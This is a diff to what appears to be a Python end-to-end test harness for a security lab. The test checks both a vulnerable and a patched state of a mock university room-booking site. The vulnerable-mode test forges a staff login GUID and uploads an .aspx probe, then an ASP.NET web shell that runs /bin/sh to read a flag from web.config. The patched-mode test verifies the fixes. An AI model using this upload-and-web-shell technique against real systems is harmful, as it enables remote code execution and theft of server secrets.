@@ -14,6 +14,7 @@ DOMAIN = os.environ.get("LAB_DOMAIN", "nclu.yuan-tw.net")
 WWW = f"https://www.{DOMAIN}"
 SSO = f"https://sso.{DOMAIN}"
 ACADE = f"https://acade.{DOMAIN}"
+SPACE = f"https://ccsys.{DOMAIN}/GA/Space"
 STUDENT = ("b11305018", os.environ["LAB_STUDENT_PASSWORD"])
 SECOPS = ("hsiehml", os.environ["LAB_SECOPS_PASSWORD"])
 FLAG_RE = re.compile(r"NCLU\{[^}<\s]+\}")
@@ -79,6 +80,92 @@ def crawl(s):
             if nxt.startswith(ACADE) and nxt not in seen:
                 queue.append(nxt)
     return found, texts
+
+
+def space_login(guid):
+    s = requests.Session()
+    r = s.get(f"{SPACE}/login.aspx", params={"GUID": guid}, allow_redirects=False, timeout=30)
+    ok = r.status_code == 302 and "Default.aspx" in r.headers.get("Location", "") and "ASP.NET_SessionId" in s.cookies
+    alert = re.search(r"alert\('([^']+)'\)", r.text)
+    return s, ok, (alert.group(1) if alert else None)
+
+
+def space_upload(s, name, content):
+    """回傳（swal 訊息, 存檔名稱或 None）；沒有上傳表單時回傳（None, None）。"""
+    page = s.get(f"{SPACE}/M050.aspx", timeout=30)
+    soup = BeautifulSoup(page.text, "html.parser")
+    form = soup.find("form", enctype=re.compile("multipart"))
+    file_input = form.find("input", type="file") if form else None
+    if not file_input:
+        return None, None
+    data = {i["name"]: i.get("value", "") for i in form.find_all("input") if i.get("name") and i.get("type", "text") in ("hidden", "text")}
+    for k in data:
+        if k.endswith("$txtTitle"):
+            data[k] = "e2e 測試文件"
+        if k.endswith("$Edit_Status"):
+            data[k] = "New"
+    btn = form.find("input", attrs={"name": re.compile(r"But_Upload$")})
+    data[btn["name"]] = btn.get("value", "")
+    r = s.post(f"{SPACE}/M050.aspx", data=data, files={file_input["name"]: (name, content.encode(), "application/octet-stream")}, timeout=60)
+    msg = re.search(r"swal\('([^']+)'\)", r.text)
+    hid = BeautifulSoup(r.text, "html.parser").find("input", attrs={"name": re.compile(r"Hid_FN$")})
+    saved = hid.get("value") if hid else None
+    return (msg.group(1) if msg else None), (saved if saved and saved.endswith(".aspx") else None)
+
+
+SHELL = """<%@ Page Language="C#" %><%@ Import Namespace="System.Diagnostics" %>
+<script runat="server">void Page_Load(object s, EventArgs e) {
+var psi = new ProcessStartInfo("/bin/sh", "-c \\"grep SystemTag web.config\\"");
+psi.WorkingDirectory = Server.MapPath("~/"); psi.RedirectStandardOutput = true; psi.UseShellExecute = false;
+Response.Write(Process.Start(psi).StandardOutput.ReadToEnd()); }</script>"""
+
+
+def space_vulnerable():
+    print("場地借用系統：GUID 登入 → M050 上傳 → 伺服器端執行")
+    _, ok, alert = space_login("AAAA")
+    check("格式錯誤 → GUID資料型態錯誤!", not ok and alert == "GUID資料型態錯誤!", str(alert))
+    _, ok, alert = space_login(str(uuid.uuid4()))
+    check("隨機 GUID → Timeout Error!", not ok and alert == "Timeout Error!", str(alert))
+    stu, ok, _ = space_login(mint("b11305018")[0])
+    check("學生可登入場地借用系統", ok)
+    check("學生沒有 M050 上傳表單", space_upload(stu, "x.pdf", "%PDF-1.4")[1] is None and space_upload(stu, "x.pdf", "%PDF-1.4")[0] is None)
+    s, ok, alert = space_login(mint("yangsh")[0])
+    check("以教職員 GUID 登入（302 + ASP.NET_SessionId）", ok, str(alert))
+    msg, probe = space_upload(s, "probe.aspx", "xqzz<%=7*6%>xqzz")
+    check("上傳 .aspx 成功並保留副檔名", msg == "已存檔完成!!" and probe is not None, f"{msg} {probe}")
+    body = s.get(f"{SPACE}/Documents/{probe}", timeout=90).text if probe else ""
+    check("探針回傳 xqzz42xqzz（伺服器端執行）", body == "xqzz42xqzz", repr(body[:80]))
+    _, shell = space_upload(s, "faq.aspx", SHELL)
+    out = s.get(f"{SPACE}/Documents/{shell}", timeout=90).text if shell else ""
+    flags = set(FLAG_RE.findall(out))
+    check("webshell 讀到 web.config 的 SystemTag 旗標", len(flags) == 1, out[:200])
+    listing = s.get(f"{SPACE}/S030.aspx", timeout=30).text
+    check("上傳的檔案出現在借用辦法清單", probe is not None and probe in listing)
+
+
+def space_patched():
+    print("場地借用系統：修補模式")
+    for user, pw in (STUDENT, SECOPS):
+        s, r = sso_login(user, pw)
+        r = s.get(f"{SSO}/Portal/Launch.aspx", params={"sys": "SPACE"}, allow_redirects=False)
+        m = re.search(r"GUID=([0-9a-f-]{36})", r.headers.get("Location", ""))
+        check(f"{user} 由入口進入場地借用系統（302 帶 GUID）", r.status_code == 302 and m is not None, r.headers.get("Location", ""))
+        if not m:
+            continue
+        sp, ok, alert = space_login(m.group(1))
+        check(f"{user} 以入口簽發的 GUID 登入", ok, str(alert))
+        _, ok2, alert2 = space_login(m.group(1))
+        check(f"{user} 同一個 GUID 第二次使用失敗", not ok2 and alert2 == "Timeout Error!", str(alert2))
+        if user == SECOPS[0]:
+            msg, _ = space_upload(sp, "x.pdf", "%PDF-1.4")
+            check("非事務組教職員沒有 M050 上傳表單", msg is None)
+        else:
+            listing = sp.get(f"{SPACE}/S030.aspx", timeout=30).text
+            old = re.findall(r"Documents/([0-9a-z]+\.aspx)", listing)
+            for f in old[:3]:
+                body = sp.get(f"{SPACE}/Documents/{f}", timeout=60).text
+                executed = "xqzz42xqzz" in body or FLAG_RE.search(body) is not None
+                check(f"先前上傳的 {f} 不再被執行", not executed, body[:80])
 
 
 def legit_flow():
@@ -170,8 +257,10 @@ def main():
     attack(expect_success=args.mode == "vulnerable")
     if args.mode == "patched":
         patched_extra(guid)
+        space_patched()
     else:
         blue_team()
+        space_vulnerable()
     print(f"\n{sum(results)}/{len(results)} 通過")
     return 0 if all(results) else 1
 
